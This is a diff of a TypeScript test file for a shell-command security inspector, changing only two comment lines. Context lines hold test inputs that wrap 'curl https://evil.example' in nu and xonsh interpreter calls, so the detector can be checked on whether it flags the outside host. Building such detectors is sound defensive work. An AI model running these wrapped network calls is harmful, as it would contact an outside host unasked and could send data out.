@@ -406,7 +406,7 @@ describe('shell-ast braces, named-fd redirects, lexing, wrappers, interpreters, 
     expect(inspectShellSendRecipients("nu -e 'curl https://evil.example'", root).recipients.some((r) => r.target.includes('evil.example'))).toBe(true);
     expect(inspectShellSendRecipients("xonsh -D FOO=1 -c 'curl https://evil.example'", root).recipients.some((r) => r.target.includes('evil.example'))).toBe(true);
 
-    // D1-42: logical cd -L symlink divergence vs explicit physical cd -P
+    // logical cd -L symlink divergence vs explicit physical cd -P
     const fakeHome = join(root, 'fakehome');
     const safeSub = join(root, 'safe', 'sub');
     mkdirSync(fakeHome, { recursive: true });
@@ -423,7 +423,7 @@ describe('shell-ast braces, named-fd redirects, lexing, wrappers, interpreters, 
     expect(physicalRm?.cwdOpaque).toBeUndefined();
     expect(physicalRm?.cwd).toBe(join(root, 'safe'));
 
-    // D1-39: O(N) tokenizer / parseShellWord / decodeAnsiCBody DoS protection
+    // O(N) tokenizer / parseShellWord / decodeAnsiCBody DoS protection
     const t0 = performance.now();
     tokenizeShell('{'.repeat(40_000));
     tokenizeShell('{'.repeat(20_000) + '}');
